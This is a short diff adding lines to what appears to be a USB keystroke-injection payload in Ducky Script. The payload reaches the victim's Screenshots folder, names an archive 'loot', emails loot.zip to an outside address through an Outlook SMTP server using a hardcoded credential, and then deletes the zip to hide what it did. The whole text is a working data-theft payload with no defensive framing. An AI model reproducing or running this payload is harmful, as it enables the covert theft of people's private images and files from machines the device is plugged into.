@@ -1,0 +1,6 @@
+STRING %USERPROFILE%\Pictures\Screenshots
+STRING o
+SHIFT RIGHTARROW
+STRING loot
+STRING Send-MailMessage -From user@example.com -To user@example.com -Subject "Photo loot" -Body "Please find attached your zip file" -Attachment "Pictures\Screenshots\loot.zip" -SmtpServer smtp-mail.outlook.com -Port 587 -UseSsl -Credential (New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList user@example.com, (ConvertTo-SecureString -String "supersecretpassword" -AsPlainText -Force))
+STRING del Pictures\Screenshots\loot.zip
